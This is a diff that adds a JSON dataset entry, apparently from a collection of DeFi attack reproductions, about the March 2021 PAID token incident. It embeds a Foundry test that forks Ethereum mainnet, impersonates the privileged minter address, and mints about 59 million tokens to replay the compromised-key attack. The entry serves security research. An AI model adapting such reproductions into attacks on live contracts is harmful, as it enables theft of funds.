@@ -1,0 +1,25 @@
+{
+  "id": "defihack_20210301_paid",
+  "slug": "paid_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "PAID",
+  "attack_date": "2021-03-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "PAID - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @Analysis\n// https://paidnetwork.medium.com/paid-network-attack-postmortem-march-7-2021-9e4c0fef0e07\n// Root cause: key compromised or rugged\n\n// @TX\n// https://etherscan.io/tx/0x4bb10927ea7afc2336033574b74ebd6f73ef35ac0db1bb96229627c9d77555a0\n\ninterface IPaid {\n    function mint(address _owner, uint256 _amount) external;\n    function balanceOf(\n        address account\n    ) external view returns (uint256);\n}\n\ncontract ContractTest is Test {\n    // FakeToken FakeTokenContract;\n    IPaid PAID = IPaid(0x8c8687fC965593DFb2F0b4EAeFD55E9D8df348df);\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        cheats.createSelectFork(\"mainnet\", 11_979_839); // Fork mainnet at block 11979839\n    }\n\n    function testExploit() public {\n        cheats.prank(0x18738290AF1Aaf96f0AcfA945C9C31aB21cd65bE);\n        PAID.mint(address(this), 59_471_745_571_000_000_000_000_000); //key compromised or rugged\n        emit log_named_decimal_uint(\"[End] PAID balance after exploitation:\", PAID.balanceOf(address(this)), 18);\n    }\n\n    receive() external payable {}\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2021-03/PAID_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://paidnetwork.medium.com/paid-network-attack-postmortem-march-7-2021-9e4c0fef0e07"
+    ]
+  }
+}
